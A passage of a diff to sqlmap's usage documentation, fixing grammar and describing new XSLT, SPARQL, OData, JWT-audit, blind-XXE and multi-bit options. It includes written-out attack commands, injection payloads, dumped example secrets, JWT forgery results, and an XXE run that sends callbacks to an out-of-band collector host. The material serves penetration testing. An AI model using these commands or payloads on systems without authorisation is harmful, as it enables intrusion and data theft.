 There are special HTTP request types which can be used to retrieve HTTP response's size without getting the HTTP body. This knowledge can be used in blind injection technique to distinguish `True` from `False` responses. When this switch is provided, sqlmap will try to test and exploit two different _NULL connection_ techniques: `Range` and `HEAD`. If any of these is supported by the target web server, speed up will come from the obvious saving of used bandwidth.
 
-These techniques are detailed in the white paper [Bursting Performances in Blind SQL Injection - Take 2 (Bandwidth)](http://www.wisec.it/sectou.php?id=472f952d79293).
+These techniques are detailed in the white paper [Bursting Performances in Blind SQL Injection - Take 2 (Bandwidth)](https://www.wisec.it/sectou.php?id=472f952d79293).
 
 Note that this switch is incompatible with switch `--text-only`.
 
@@ -852,10 +1097,10 @@ Note that this switch is incompatible with switch `--text-only`.
 
 Option: `--threads`
 
-It is possible to specify the maximum number of concurrent HTTP(S) requests that sqlmap is allowed to do.
-This feature relies on [multi-threading](http://en.wikipedia.org/wiki/Multithreading) concept and inherits both its pro and its cons.
+It is possible to specify the maximum number of concurrent HTTP(S) requests that sqlmap is allowed to make.
+This feature relies on [multi-threading](https://en.wikipedia.org/wiki/Multithreading) concept and inherits both its pros and its cons.
 
-This features applies to the brute-force switches and when the data fetching is done through any of the blind SQL injection techniques. For the latter case, sqlmap first calculates the length of the query output in a single thread, then starts the multi-threading. Each thread is assigned to retrieve one character of the query output. The thread ends when that character is retrieved - with the bisection algorithm this typically takes about seven HTTP(S) requests for an ASCII character (fewer for common characters when Huffman coding kicks in during dumping, and more for multi-byte/Unicode characters).
+This feature applies to the brute-force switches and when the data fetching is done through any of the blind SQL injection techniques. For the latter case, sqlmap first calculates the length of the query output in a single thread, then starts the multi-threading. Each thread is assigned to retrieve one character of the query output. The thread ends when that character is retrieved - with the bisection algorithm this typically takes about seven HTTP(S) requests for an ASCII character (fewer for common characters when Huffman coding kicks in during dumping, and more for multi-byte/Unicode characters).
 
 The maximum number of concurrent requests is set to **10** for performance and site reliability reasons.
 
@@ -871,11 +1116,11 @@ By default sqlmap tests all GET parameters and POST parameters. When the value o
 
 For instance, to test for GET parameter `id` and for HTTP `User-Agent` only, provide `-p "id,user-agent"`.
 
-In case that user wants to exclude certain parameters from testing, he can use option `--skip`. That is especially useful in cases when you want to use higher value for `--level` and test all available parameters excluding some of HTTP headers normally being tested.
+In case the user wants to exclude certain parameters from testing, they can use the option `--skip`. That is especially useful in cases when you want to use higher value for `--level` and test all available parameters excluding some of HTTP headers normally being tested.
 
 For instance, to skip testing for HTTP header `User-Agent` and HTTP header `Referer` at `--level=5`, provide `--skip="user-agent,referer"`.
 
-There is also a possibility to exclude certain parameters from testing based on a regular expression run on their names. In those kind of cases user can use option `--param-exclude`.
+There is also a possibility to exclude certain parameters from testing based on a regular expression run on their names. In those kinds of cases the user can use the option `--param-exclude`.
 
 For instance, to skip testing for parameters which contain string `token` or `session` in their names, provide `--param-exclude="token|session"`.
 
@@ -885,9 +1130,9 @@ Finally, `--skip-static` tells sqlmap to skip parameters that do not appear to b
 
 #### URI injection point
 
-There are special cases when injection point is within the URI itself. sqlmap does not perform any automatic test against URI paths, unless manually pointed to. You have to specify these injection points in the command line by appending an asterisk (`*`) (Note: Havij style `%INJECT HERE%` is also supported) after each URI point that you want sqlmap to test for and exploit a SQL injection. 
+There are special cases when the injection point is within the URI itself. sqlmap does not perform any automatic test against URI paths, unless manually pointed to. You have to specify these injection points in the command line by appending an asterisk (`*`) (Note: Havij style `%INJECT HERE%` is also supported) after each URI point that you want sqlmap to test for and exploit a SQL injection. 
 
-This is particularly useful when, for instance, Apache web server's [mod_rewrite](http://httpd.apache.org/docs/current/mod/mod_rewrite.html) module is in use or other similar technologies.
+This is particularly useful when, for instance, Apache web server's [mod_rewrite](https://httpd.apache.org/docs/current/mod/mod_rewrite.html) module is in use or other similar technologies.
 
 An example of valid command line would be:
 
@@ -1007,19 +1252,19 @@ In cases when sqlmap needs to invalidate original parameter value (e.g. `id=13`)
 
 Switch: `--no-cast`
 
-When retrieving results, sqlmap uses a mechanism where all entries are being casted to string type and replaced with a whitespace character in case of `NULL` values. That is being made to prevent any erroneous states (e.g. concatenation of `NULL` values with string values) and to easy the data retrieval process itself. Nevertheless, there are reported cases (e.g. older versions of MySQL DBMS) where this mechanism needed to be turned-off (using this switch) because of problems with data retrieval itself (e.g. `None` values are returned back).
+When retrieving results, sqlmap uses a mechanism where all entries are being cast to string type and replaced with a whitespace character in case of `NULL` values. That is being made to prevent any erroneous states (e.g. concatenation of `NULL` values with string values) and to ease the data retrieval process itself. Nevertheless, there are reported cases (e.g. older versions of MySQL DBMS) where this mechanism needed to be turned off (using this switch) because of problems with data retrieval itself (e.g. `None` values are returned back).
 
 ### Turn off string escaping mechanism
 
 Switch: `--no-escape`
 
-In cases when sqlmap needs to use (single-quote delimited) string values inside payloads (e.g. `SELECT 'foobar'`), those values are automatically being escaped (e.g. `SELECT CHAR(102)+CHAR(111)+CHAR(111)+CHAR(98)+CHAR(97)+CHAR(114)`). That is being done because of two things: obfuscation of payload content and preventing potential problems with query escaping mechanisms (e.g. `magic_quotes` and/or `mysql_real_escape_string`) at the back-end server. User can use this switch to turn it off (e.g. to reduce payload size).
+In cases when sqlmap needs to use (single-quote delimited) string values inside payloads (e.g. `SELECT 'foobar'`), those values are automatically being escaped (e.g. `SELECT CHAR(102)+CHAR(111)+CHAR(111)+CHAR(98)+CHAR(97)+CHAR(114)`). That is being done because of two things: obfuscation of payload content and preventing potential problems with query escaping mechanisms (e.g. `magic_quotes` and/or `mysql_real_escape_string`) at the back-end server. The user can use this switch to turn it off (e.g. to reduce payload size).
 
 ### Custom injection payload
 
 Options: `--prefix` and `--suffix`
 
-In some circumstances the vulnerable parameter is exploitable only if the user provides a specific suffix to be appended to the injection payload. Another scenario where these options come handy presents itself when the user already knows that query syntax and want to detect and exploit the SQL injection by directly providing a injection payload prefix and suffix. 
+In some circumstances the vulnerable parameter is exploitable only if the user provides a specific suffix to be appended to the injection payload. Another scenario where these options come handy presents itself when the user already knows the query syntax and wants to detect and exploit the SQL injection by directly providing an injection payload prefix and suffix. 
 
 Example of vulnerable source code:
 
@@ -1125,13 +1370,13 @@ These options can be used to customize the detection phase.
 
 Option: `--level`
 
-This option requires an argument which specifies the level of tests to perform. There are **five** levels. The default value is **1** where limited number of tests (requests) are performed. Vice versa, level **5** will test verbosely for a much larger number of payloads and boundaries (as in pair of SQL payload prefix and suffix). The payloads used by sqlmap are specified in the textual file `xml/payloads.xml`. Following the instructions on top of the file, if sqlmap misses an injection, you should be able to add your own payload(s) to test for too!
+This option requires an argument which specifies the level of tests to perform. There are **five** levels. The default value is **1** where a limited number of tests (requests) are performed. Vice versa, level **5** will test verbosely for a much larger number of payloads and boundaries (as in pair of SQL payload prefix and suffix). The payloads used by sqlmap are specified in the XML files under `data/xml/payloads/`. Following the instructions on top of `data/xml/payloads/boolean_blind.xml`, if sqlmap misses an injection, you should be able to add your own payload(s) to test for too!
 
-Not only this option affects which payload sqlmap tries, but also which injection points are taken in exam: GET and POST parameters are **always** tested, HTTP Cookie header values are tested from level **2** and HTTP User-Agent/Referer headers' value is tested from level **3**.
+Not only this option affects which payload sqlmap tries, but also which injection points are taken into account: GET and POST parameters are **always** tested, HTTP Cookie header values are tested from level **2** and HTTP User-Agent/Referer headers' value is tested from level **3**.
 
 All in all, the harder it is to detect a SQL injection, the higher the `--level` must be set.
 
-It is strongly recommended to higher this value before reporting to the mailing list that sqlmap is not able to detect a certain injection point. 
+It is strongly recommended to raise this value before reporting to the mailing list that sqlmap is not able to detect a certain injection point. 
 
 ### Risk
 
@@ -1139,24 +1384,24 @@ Option: `--risk`
 
 This option requires an argument which specifies the risk of tests to perform. There are **three** risk values. The default value is **1** which is innocuous for the majority of SQL injection points. Risk value 2 adds to the default level the tests for heavy query time-based SQL injections and value 3 adds also `OR`-based SQL injection tests.
 
-In some instances, like a SQL injection in an `UPDATE` statement, injecting an `OR`-based payload can lead to an update of all the entries of the table, which is certainly not what the attacker wants. For this reason and others this option has been introduced: the user has control over which payloads get tested, the user can arbitrarily choose to use also potentially dangerous ones. As per the previous option, the payloads used by sqlmap are specified in the textual file `xml/payloads.xml` and you are free to edit and add your owns.
+In some instances, like a SQL injection in an `UPDATE` statement, injecting an `OR`-based payload can lead to an update of all the entries of the table, which is certainly not what the attacker wants. For this reason and others this option has been introduced: the user has control over which payloads get tested, the user can arbitrarily choose to use also potentially dangerous ones. As per the previous option, the payloads used by sqlmap are specified in the XML files under `data/xml/payloads/` and you are free to edit and add your own.
 
 ### Page comparison
 
 Options: `--string`, `--not-string`, `--regexp` and `--code`
 
 By default the distinction of a `True` query from a `False` one (rough concept behind boolean-based blind SQL injection vulnerabilities) is done by comparing the injected requests page content with the original not injected page content.
-Not always this concept works because sometimes the page content changes at each refresh even not injecting anything, for instance when the page has a counter, a dynamic advertisement banner or any other part of the HTML which is rendered dynamically and might change in time not only consequently to user's input. To bypass this limit, sqlmap tries hard to identify these snippets of the response bodies and deal accordingly. Sometimes it may fail, that is why the user can provide a string (`--string` option) which **should** be present on original page (though it is not a requirement) **and** on all True injected query pages, but that it is **not** on the False ones. Instead of static string, the user can provide a regular expression (`--regexp` option). Alternatively, user can provide a string (`--not-string` option) which is **not** present on original page **and** not on all True injected query pages, but appears **always** on False ones.
+Not always this concept works because sometimes the page content changes at each refresh even not injecting anything, for instance when the page has a counter, a dynamic advertisement banner or any other part of the HTML which is rendered dynamically and might change in time not only consequently to user's input. To bypass this limit, sqlmap tries hard to identify these snippets of the response bodies and deal accordingly. Sometimes it may fail, that is why the user can provide a string (`--string` option) which **should** be present on original page (though it is not a requirement) **and** on all True injected query pages, but that it is **not** on the False ones. Instead of static string, the user can provide a regular expression (`--regexp` option). Alternatively, the user can provide a string (`--not-string` option) which is **not** present on original page **and** not on all True injected query pages, but appears **always** on False ones.
 
-Such data is easy for an user to retrieve, simply try to inject into the affected parameter an invalid value and compare manually the original (not injected) page content with the injected wrong page content. This way the distinction will be based upon string presence or regular expression match. 
+Such data is easy for a user to retrieve, simply try to inject into the affected parameter an invalid value and compare manually the original (not injected) page content with the injected wrong page content. This way the distinction will be based upon string presence or regular expression match. 
 
-In cases when user knows that the distinction of a `True` query from a `False` one can be done using HTTP code (e.g. `200` for `True` and `401` for `False`), he can provide that information to sqlmap (e.g. `--code=200`).
+In cases when the user knows that the distinction of a `True` query from a `False` one can be done using HTTP code (e.g. `200` for `True` and `401` for `False`), they can provide that information to sqlmap (e.g. `--code=200`).
 
 Switches: `--text-only` and `--titles`
 
-In cases when user knows that the distinction of a `True` query from a `False` one can be done using HTML title (e.g. `Welcome` for `True` and `Forbidden` for `False`), he can turn turn on title-based comparison using switch `--titles`.
+In cases when the user knows that the distinction of a `True` query from a `False` one can be done using HTML title (e.g. `Welcome` for `True` and `Forbidden` for `False`), they can turn on title-based comparison using switch `--titles`.
 
-In cases with lot of active content (e.g. scripts, embeds, etc.) in the HTTP responses' body, you can filter pages (switch `--text-only`) just for their textual content. This way, in a good number of cases, you can automatically tune the detection engine.
+In cases with a lot of active content (e.g. scripts, embeds, etc.) in the HTTP responses' body, you can filter pages (switch `--text-only`) just for their textual content. This way, in a good number of cases, you can automatically tune the detection engine.
 
 Switch: `--lengths`
 
@@ -1172,7 +1417,7 @@ Option: `--technique`
 
 This option can be used to specify which SQL injection type to test for. By default sqlmap tests for **all** types/techniques it supports.
 
-In certain situations you may want to test only for one or few specific types of SQL injection thought and this is where this option comes into play. 
+In certain situations you may want to test only for one or a few specific types of SQL injection though and this is where this option comes into play. 
 
 This option requires an argument. Such argument is a string composed by any combination of `B`, `E`, `U`, `S`, `T` and `Q` characters where each letter stands for a different technique: 
 
@@ -1185,11 +1430,11 @@ This option requires an argument. Such argument is a string composed by any comb
 
 For instance, you can provide `ES` if you want to test for and exploit error-based and stacked queries SQL injection types only. The default value is `BEUSTQ`. 
 
-Note that the string must include stacked queries technique letter, `S`, when you want to access the file system, takeover the operating system or access Windows registry hives. 
+Note that the string must include stacked queries technique letter, `S`, when you want to access the file system, take over the operating system or access Windows registry hives. 
 
 ### Non-SQL injection techniques
 
-Options: `--nosql`, `--graphql`, `--ldap`, `--xpath`, `--ssti`, `--xxe` and `--hql`
+Options: `--nosql`, `--graphql`, `--ldap`, `--xpath`, `--ssti`, `--xxe`, `--hql`, `--xslt`, `--sparql`, `--odata` and `--jwt`
 
 Besides classic SQL injection, sqlmap can also detect and exploit several other server-side injection classes, each enabled by its own dedicated switch:
 
@@ -1200,8 +1445,12 @@ Besides classic SQL injection, sqlmap can also detect and exploit several other 
 * `--ssti`: server-side template injection (Jinja2, Twig, Mako, Freemarker, Velocity, Thymeleaf, SpringEL, ERB, Pug, Handlebars, Struts2/OGNL)
 * `--xxe`: XML External Entity (XXE) injection
 * `--hql`: HQL/JPQL (Hibernate ORM) injection
+* `--xslt`: XSLT injection (user input compiled into a stylesheet)
+* `--sparql`: SPARQL injection (RDF triple stores, e.g. Apache Jena/Fuseki)
+* `--odata`: OData `$filter` injection
+* `--jwt`: JSON Web Token (JWT) audit (forgery acceptance, weak HMAC secret, SQL injection through the `kid` header or the claims)
 
-Only one of these switches may be used per run. Each technique is **self-contained**: it confirms the injection and automatically extracts (or exploits) whatever that particular vector can reach, so the SQL enumeration options (e.g. `--banner`, `--dbs`, `--tables`, `--dump`) do not map onto these back-ends and are ignored. Being auxiliary/independent switches, they auto-exploit as far as the vector safely allows - dumping the reachable collection/document/directory, walking the XML tree, reading files, or (for SSTI, where the engine permits it) advising and running OS commands. As with SQL injection, they honor `--level` (for instance, `Cookie` parameters are only tested from `--level 2`).
+Only one of these switches may be used per run. Each technique is **self-contained**: it confirms the injection and automatically extracts (or exploits) whatever that particular vector can reach, so the SQL enumeration options (e.g. `--banner`, `--dbs`, `--tables`, `--dump`) do not map onto these back-ends and are ignored. Being auxiliary/independent switches, they auto-exploit as far as the vector safely allows - dumping the reachable collection/document/directory, walking the XML tree, reading files, or (for SSTI, where the engine permits it) advising and running OS commands. Where applicable, they honor `--level` as with SQL injection (for instance, `Cookie` parameters are only tested from `--level 2`), while `--xslt`, `--sparql` and `--odata` test only GET and POST parameters and `--jwt` audits the first token it finds anywhere in the request.
 
 Blind extraction across these engines is careful about *unknown* observations: a transport failure, a WAF/rate-limit page, a back-end error or an ambiguous oracle reading is treated as **inconclusive** (retried, then the affected value/row is aborted or marked partial) rather than being silently coerced into a wrong bit - so recovered data is either trustworthy or visibly flagged as partial.
 
@@ -1230,7 +1479,7 @@ NoSQL: GET parameter 'name' in-band records [5]:
 | 1        | luther                             | blisset           |
 | 2        | fluffy                             | bunny             |
 | 3        | wu                                 | ming              |
-| 4        | sqlmap/1.0-dev (http://sqlmap.org) | user agent header |
+| 4        | sqlmap/1.0-dev (https://sqlmap.org) | user agent header |
 | 5        | null                               | nameisnull        |
 +----------+------------------------------------+-------------------+
 [xx:xx:03] [INFO] NoSQL scan complete
@@ -1402,15 +1651,180 @@ Parameter: (custom) BODY
 
 For a truly blind target (no in-band reflection and no error leakage), an out-of-band channel can be used by pointing sqlmap at a collector with `--oob-server` (and `--oob-token` when it is a self-hosted, authenticated one); this is opt-in, since it involves a third-party/hosted service.
 
+#### Blind (out-of-band) XXE (`--oob-server` and `--oob-token`)
+
+Options: `--oob-server` and `--oob-token`
+
+When the XML body is processed but nothing comes back in the response (no reflection, no error leakage), sqlmap first tries a time-based check that needs no third party at all: an external entity pointing to a non-routable host makes a fetching parser stall, and that delay is measured against a control request. Only after that does it consider an out-of-band channel, where the target's parser is made to call back to an interaction (collector) server, which is the definitive proof of blind XXE.
+
+Because such a channel involves contacting an outside service, it is strictly opt-in. Without any of these options sqlmap asks `do you want sqlmap to use a public out-of-band service (interactsh/webhook.site) for blind XXE? [y/N]`, and as the default answer is "no", a `--batch` run will never silently phone a public service. If you answer "yes", one of the public interactsh servers (e.g. `oast.fun`, `oast.pro`) is used for the callback. Note that the optional library `pycryptodome` is required for this, otherwise the out-of-band test is skipped.
+
+Option `--oob-server` points sqlmap to an interaction server of your choice (typically a self-hosted `interactsh-server`), which also counts as your consent, so there is no prompt. The value is a host name, optionally with a scheme (e.g. `--oob-server=http://oob.example.com`), HTTPS being used if none is given. Your own server is treated as any other target, so a self-signed certificate is fine. If that server requires authentication, provide its token with option `--oob-token` (sent in the `Authorization` header). The token is used only together with an explicitly provided `--oob-server` and is never sent to a public server. To turn off the out-of-band test (and its prompt) altogether, use `--oob-server=none`.
+
+By default the out-of-band channel is used only to confirm the vulnerability (and to tell whether the callback came over HTTP or just DNS). An actual file exfiltration is attempted only if you ask for a file with `--file-read`. That one requires hosting a malicious external DTD, which is done on a public service (`webhook.site`), so even with your own `--oob-server` sqlmap will ask separately (again with the default answer "no").
+
+Example against a blind XML endpoint, using a self-hosted collector:
+
+```
+$ python sqlmap.py -u "http://www.target.com/api/import" --data="<user><name>luther</name></user>" --xxe --oob-server=oob.example.com --oob-token=s3cr3tt0k3n --batch
+```
+
 #### HQL/JPQL injection (`--hql`)
 
 `--hql` detects Hibernate ORM (HQL/JPQL) injection. Because HQL compiles down to SQL, a bare boolean break-out is indistinguishable from ordinary SQL injection, so sqlmap confirms HQL only on positive ORM evidence - either a reflected Hibernate parser diagnostic or an ORM-only construct (e.g. Hibernate's `str()` function) that plain SQL rejects - and then blindly enumerates the mapped entities, their attributes and rows. If no ORM evidence is found it says so and advises re-running without `--hql` to test for classic SQL injection instead.
+
+#### XSLT injection (`--xslt`)
+
+When a web application builds an XSL stylesheet by concatenating user input (e.g. a template name, or a sort key that ends up inside `select="..."`), the attacker gets the whole transformation language, not just a value. sqlmap tests the GET and POST parameters (`-p` is honored) and probes two different contexts separately: input landing between elements, where whole XSLT instructions can be introduced (element context), and input landing inside an attribute value, where only an XPath expression fits (value context). Where possible, the engine names itself through `system-property('xsl:vendor')`, otherwise the injection is confirmed by in-band arithmetic evaluation or, for slots that reflect nothing at all, by a compile differential (a broken expression fails to compile while a balanced one does not).
+
+Once confirmed, sqlmap dumps the XML document the stylesheet transforms and tries to harvest a set of files through the engine. Keep in mind that without an extension function `document()` only reads well-formed XML and `unparsed-text()` needs an XSLT 2.0+ engine, so on a plain XSLT 1.0 engine (e.g. libxslt) this often ends empty-handed:
+
+```
+$ python sqlmap.py -u "http://192.168.30.7/xslt/element?tpl=x" --xslt --batch
+
+[...]
+[xx:xx:49] [INFO] testing XSLT injection on GET parameter 'tpl'
+[xx:xx:49] [INFO] GET parameter 'tpl' is vulnerable to XSLT injection (engine: 'libxslt', element context)
+---
+Parameter: tpl (GET)
+    Type: XSLT injection
+    Title: XSLT in-band (engine fingerprint)
+    Payload: tpl=<xsl:value-of select="concat('dqctv','twpem',system-property('xsl:vendor'),'dqctv','twpem')"/>
+    Engine: libxslt
+---
+[xx:xx:49] [INFO] dumping the XML document the stylesheet transforms (117 characters)
+XSLT: GET parameter 'tpl' source document
+<catalog><item><name>luther</name><price>10</price></item><item><name>fluffy</name><price>20</price></item></catalog>
+[xx:xx:49] [INFO] harvesting reachable files through the XSLT engine
+[xx:xx:49] [INFO] no file could be read automatically (without an extension function, document() needs well-formed XML and unparsed-text() needs XSLT 2.0+)
+[xx:xx:49] [INFO] use option '--file-read' to read a specific file
+[xx:xx:49] [INFO] XSLT scan complete
+```
+
+In the element context sqlmap also checks for the processor's extension bridges (PHP `php:function` and Xalan `java:`). A confirmed read bridge gives arbitrary file read even on an XSLT 1.0 engine, which is then used both for the automatic harvest and for `--file-read`. OS command execution through `php:function` is run only when you explicitly ask for it with `--os-cmd` or `--os-shell`, just like with SQL injection and SSTI. File write (EXSLT `exsl:document`) and `saxon:eval` are only reported as available, never exercised. There is no out-of-band (blind) mode for XSLT, so a target with neither in-band nor error surface is out of reach.
+
+#### SPARQL injection (`--sparql`)
+
+Applications on top of RDF triple stores (e.g. Apache Jena/Fuseki) usually put the user input inside a string literal of a `FILTER` (e.g. `FILTER(?name = "<input>")`). Breaking out of that literal turns the filter into a boolean controlled by sqlmap, which is then used as a boolean-based blind oracle. To not mistake an ordinary SQL injection for SPARQL, the finding has to be confirmed by a SPARQL-only construct (or a SPARQL parser error message). If a parameter turns out to be injectable, but not specifically through SPARQL, sqlmap says so and advises to rerun without `--sparql`.
+
+The extraction is schema-agnostic, meaning that no prior knowledge of the ontology is needed: sqlmap counts the triples and the distinct predicates of the default graph, retrieves each predicate IRI and then a sample of triple objects (that is where the data usually sits). It retrieves at most 64 predicates and 64 objects, each up to 1024 characters long:
+
+```
+$ python sqlmap.py -u "http://192.168.30.7/sparql/search?q=luther" -p q --sparql --batch
+
+[...]
+[xx:xx:49] [INFO] testing SPARQL injection on GET parameter 'q'
+[xx:xx:49] [INFO] GET parameter 'q' reaches a SPARQL parser (back-end: 'Apache Jena / Fuseki')
+[xx:xx:49] [INFO] GET parameter 'q' is vulnerable to SPARQL injection (back-end: 'Apache Jena / Fuseki')
+---
+Parameter: q (GET)
+    Type: SPARQL injection
+    Title: SPARQL boolean-based blind
+    Payload: q=onsdmmadyy" || (1=1) || ""!="
+---
+[xx:xx:49] [INFO] default graph holds 3 distinct predicate(s) and 3 triple(s)
+SPARQL: distinct predicates in the default graph
++---+--------------------------------+
+| # | predicate                      |
++---+--------------------------------+
+| 1 | http://example.org/flag        |
+| 2 | http://xmlns.com/foaf/0.1/mbox |
+| 3 | http://xmlns.com/foaf/0.1/name |
++---+--------------------------------+
+SPARQL: objects in the default graph (first 3, ordered)
++---+--------------------+
+| # | object             |
++---+--------------------+
+| 1 | S3CR3Tvalue        |
+| 2 | luther             |
+| 3 | luther@example.org |
++---+--------------------+
+[xx:xx:51] [INFO] SPARQL scan complete
+```
+
+#### OData injection (`--odata`)
+
+REST APIs built on OData (e.g. ASP.NET Web API) often turn a plain parameter into a `$filter` expression (e.g. `?name=luther` becomes `$filter=Name eq 'luther'`). Breaking out of the string literal makes the filter a boolean controlled by sqlmap, so the returned entity set is either populated or empty depending on a condition of its choice. As with SPARQL, the finding is attributed to OData only after an OData-only construct (e.g. `length()` or `startswith()` on a literal) or an OData error message confirms it. The OData version is fingerprinted too (v4 speaks `contains()`, while v2/v3 speak `substringof()`).
+
+Through that oracle sqlmap finds the key property, pins down each entity by its key and blindly retrieves its string properties, including the ones the endpoint never `$select`-ed for you. It dumps up to 20 entities, each property value up to 256 characters long:
+
+```
+$ python sqlmap.py -u "http://192.168.30.7/odata/search?name=luther" -p name --odata --batch
+
+[...]
+[xx:xx:49] [INFO] testing OData injection on GET parameter 'name'
+[xx:xx:49] [INFO] GET parameter 'name' reaches an OData service (framework: 'Microsoft OData (WebAPI/.NET)')
+[xx:xx:49] [INFO] GET parameter 'name' is vulnerable to OData injection (framework: 'Microsoft OData (WebAPI/.NET)' v4)
+---
+Parameter: name (GET)
+    Type: OData injection
+    Title: OData $filter boolean-based blind
+    Payload: name=jfwgjjgetz' or (1 eq 1) or '1' eq '2
+---
+[xx:xx:49] [INFO] key property 'Id' (3 entities), reachable properties: Id, Name, Secret
+OData: entities dumped through '$filter' (3)
++----+--------+-------------+
+| Id | Name   | Secret      |
++----+--------+-------------+
+| 1  | luther | S3CR3Tvalue |
+| 2  | fluffy | hunter2     |
+| 3  | wu     | letmein     |
++----+--------+-------------+
+[xx:xx:50] [INFO] OData scan complete
+```
+
+Both `--sparql` and `--odata` (as well as `--xslt`) test only GET and POST parameters, so `Cookie` and other header values are not tested by them regardless of `--level`. Even without these switches, a regular sqlmap run will hint at them (e.g. `heuristic (OData) test shows that GET parameter 'name' might be vulnerable to OData $filter injection (rerun with switch '--odata')`) when a characteristic error message shows up in the response.
+
+#### JSON Web Token audit (`--jwt`)
+
+Unlike the other switches in this section, `--jwt` is not about a particular parameter, but about the JSON Web Token the request carries (e.g. a session cookie or an `Authorization: Bearer ...` header provided with `--cookie` or `-H`). sqlmap takes the first token it finds, looking in GET, POST and `Cookie` parameters first, then in HTTP headers. Because of that, `-p` and `--level` do not apply here (e.g. a token inside a cookie is audited already at the default level).
+
+Even without the switch, every run passively looks for tokens in the request and reports obvious offline weaknesses (e.g. `alg:none`, an HMAC secret from a small set of well-known ones, unsafe key headers like `jku`/`x5u`/`jwk`, a missing `exp` claim):
+
+```
+$ python sqlmap.py -u "http://192.168.30.7/jwt?x=1" --cookie="session=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCIsImtpZCI6ImtleTEifQ.eyJ1c2VyIjoiZ3Vlc3QiLCJyb2xlIjoidXNlciIsImV4cCI6OTk5OTk5OTk5OX0.guXWPJBgffYdUY2pYBeXWBAwb1GGzS8w_5q_5Ekv4b4" --batch
+
+[...]
+[xx:xx:49] [INFO] heuristic (JWT) test shows that the request carries a JSON Web Token (rerun with switch '--jwt')
+[xx:xx:49] [INFO] JWT weakness (critical): HMAC secret recovered ('secret')
+[xx:xx:49] [INFO] JWT weakness (info): header carries 'kid'
+[...]
+```
+
+With `--jwt` the full audit is run instead of the SQL injection tests. For an HS* signed token it tries to recover the signing secret using sqlmap's default dictionary (up to 2,000,000 words). Then it calibrates an oracle by comparing the response for the original token with the one for a deliberately broken token (HTTP codes 401 and 403 are taken as valid answers here) and actively checks which forgeries the server actually accepts: an invalid signature, an unsigned (`alg:none`) token and, when the token can be re-signed, an expired one. Finally, it probes the `kid` header and (only when it is able to re-sign the token, i.e. with a recovered secret or an accepted `alg:none`) the individual claims for error-based and boolean-based SQL injection. Each finding is marked either as "confirmed" or as a mere "candidate":
+
+```
+$ python sqlmap.py -u "http://192.168.30.7/jwt?x=1" --cookie="session=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCIsImtpZCI6ImtleTEifQ.eyJ1c2VyIjoiZ3Vlc3QiLCJyb2xlIjoidXNlciIsImV4cCI6OTk5OTk5OTk5OX0.guXWPJBgffYdUY2pYBeXWBAwb1GGzS8w_5q_5Ekv4b4" --jwt --batch
+
+[...]
+[xx:xx:49] [INFO] found a JSON Web Token in the Cookie parameter (algorithm 'HS256')
+[xx:xx:49] [INFO] attempting to recover the HMAC signing secret from the wordlist
+[xx:xx:49] [WARNING] JWT confirmed [critical]: HMAC secret recovered ('secret') (arbitrary tokens can be forged and re-signed)
+[xx:xx:49] [WARNING] JWT confirmed [critical]: server accepts an unsigned ('alg':'none') token (any claim can be forged without a key)
+[xx:xx:49] [WARNING] JWT confirmed [critical]: 'kid' header is vulnerable to error-based SQL injection (the key identifier reaches a back-end query)
+[xx:xx:49] [WARNING] JWT confirmed [high]: server accepts an expired token (expiry ('exp') is not enforced - stolen tokens never lapse)
+[xx:xx:49] [INFO] JWT audit is self-contained, so SQL enumeration switches (e.g. --banner, --dbs, --tables) do not apply here
+```
+
+If the endpoint responds the same to a valid and to a broken token (or its content is too dynamic), forged tokens can't be confirmed and only the offline findings are reported.
 
 ### Seconds to delay the DBMS response for time-based blind SQL injection
 
 Option: `--time-sec`
 
-It is possible to set the seconds to delay the response when testing for time-based blind SQL injection, by providing the `--time-sec` option followed by an integer. By default it's value is set to **5 seconds**. 
+It is possible to set the seconds to delay the response when testing for time-based blind SQL injection, by providing the `--time-sec` option followed by an integer. By default its value is set to **5 seconds**. 
+
+### Disable the statistical model for time-based blind SQL injection
+
+Switch: `--disable-stats`
+
+By default, sqlmap does not judge a time-based response simply by looking at the stopwatch. It first collects a number of normal response times (that's the "time-based comparison requires larger statistical model, please wait" message you see at the start) and then considers a response delayed only if it stands out clearly from that model, using its average plus a multiple of the standard deviation. This keeps things reliable on connections with jitter, and it is also what lets sqlmap offer to optimize the `--time-sec` value on the fly.
+
+There are cases when this model gets in the way, for example when the target's normal response times are so erratic that the collected sample doesn't describe them well, and you would rather have a plain, predictable rule. With switch `--disable-stats` sqlmap skips the statistical model altogether and treats a response as delayed when it took at least `--time-sec` seconds. Because of that, make sure that the value of `--time-sec` is comfortably larger than the normal response time of the target page, otherwise every slow response will be read as a positive one.
+
+```
+$ python sqlmap.py -u "http://www.target.com/vuln.php?id=1" --technique=T --time-sec=10 --disable-stats --banner
+```
 
 ### HTTP/2 timeless timing
 
@@ -1424,11 +1838,41 @@ The oracle is only valid when the target actually processes the two multiplexed 
 
 Because it avoids the multi-second `SLEEP` per bit, `--timeless` is substantially **faster and stealthier** than classic time-based blind on a qualifying HTTP/2 target.
 
+### Multi-bit boolean-based blind retrieval
+
+Switch: `--multi-bit`
+
+Classic boolean-based blind SQL injection reads just one bit of information per request, because each response is reduced to a simple *true* or *false*. However, pages that render a list of rows (e.g. search results, product listings) actually tell much more than that, as it can be seen *which* rows came back. When switch `--multi-bit` is provided, sqlmap tries to turn this into a wider channel by making each rendered row stand for one bit of the value being retrieved, so a single response can carry a whole character (or even several of them) instead of one bit.
+
+sqlmap first discovers and calibrates such row channel on the injectable parameter, and if it can't find a usable one it silently carries on with the usual bisection. Every value retrieved this way is also confirmed back against the target, and in case of any doubt sqlmap falls back to the single-bit inference for that value, so you shouldn't get wrong results because of it. This feature applies only to the boolean-based blind technique and it is currently supported for MySQL, PostgreSQL, Microsoft SQL Server, Oracle and SQLite. Bear in mind that, to read more rows than the page normally shows, it may use `OR` payloads (similar to those used at `--risk 3`), which is the reason why it is not turned on by default. If the target page looks like a good candidate, sqlmap will tell you about it during a normal run (e.g. "target response contains 30 rows, so switch '--multi-bit' could retrieve several bits per request instead of one").
+
+Example against a SQLite target:
+
+```
+$ python sqlmap.py -u "http://192.168.30.7/list?min=0" --technique=B --multi-bit --banner -T users -C name --dump --stop 5
+[...]
+[xx:xx:29] [INFO] fetching banner
+[xx:xx:29] [WARNING] running in a single-thread mode. Please consider usage of option '--threads' for faster data retrieval
+[xx:xx:29] [INFO] retrieved: 
+[xx:xx:29] [INFO] parameter 'min' supports multi-bit retrieval (narrow, 30 rows, 8 bits per request)
+[xx:xx:29] [INFO] retrieved: 3.45.1
+web application technology: Express
